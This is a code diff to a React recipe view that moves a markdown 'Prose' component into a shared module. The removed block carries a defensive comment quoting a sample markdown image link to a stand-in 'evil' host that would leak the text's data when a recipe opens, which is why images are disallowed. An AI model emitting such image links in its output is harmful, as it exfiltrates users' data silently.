@@ -7,63 +7,10 @@ import type {
 } from "@bessel/client";
 import { AlertTriangle, Clock, Flame, Lightbulb, Users } from "lucide-react";
 import { type ReactNode, useState } from "react";
-import ReactMarkdown, { type Components } from "react-markdown";
-import remarkGfm from "remark-gfm";
+import { Prose } from "@/components/prose";
 import { cn } from "@/lib/utils";
 import { describeRecipe, formatAmount, formatMinutes } from "./recipe-meta";
 import { RECIPE_TYPE_META, typeGradient, typeTint } from "./recipe-style";
-
-const PROSE: Components = {
-  p: ({ children }) => <p className="my-1.5 leading-relaxed">{children}</p>,
-  ul: ({ children }) => (
-    <ul className="my-1.5 list-disc space-y-1 pl-5 marker:text-white/30">
-      {children}
-    </ul>
-  ),
-  ol: ({ children }) => (
-    <ol className="my-1.5 list-decimal space-y-1 pl-5 marker:text-white/40">
-      {children}
-    </ol>
-  ),
-  strong: ({ children }) => (
-    <strong className="font-semibold text-white/90">{children}</strong>
-  ),
-  a: ({ children, href }) => (
-    <a
-      href={href}
-      target="_blank"
-      rel="noreferrer"
-      className="text-primary-300 underline-offset-2 hover:underline"
-    >
-      {children}
-    </a>
-  ),
-  code: ({ children }) => (
-    <code className="rounded bg-white/[0.06] px-1 py-px text-primary-300">
-      {children}
-    </code>
-  ),
-};
-
-/** Light markdown for free text: bold, italics, lists, links. */
-function Prose({ text, className }: { text: string; className?: string }) {
-  return (
-    <div
-      className={cn("[&>*:first-child]:mt-0 [&>*:last-child]:mb-0", className)}
-    >
-      {/* No images: recipe text can come from an assistant or a web page, and an image loads by itself, so
-          ![](https://evil/?data=…) would send whatever the text holds to that server when the recipe is opened. */}
-      <ReactMarkdown
-        remarkPlugins={[remarkGfm]}
-        components={PROSE}
-        disallowedElements={["img"]}
-        unwrapDisallowed
-      >
-        {text}
-      </ReactMarkdown>
-    </div>
-  );
-}
 
 function SectionHeading({ children }: { children: ReactNode }) {
   return (
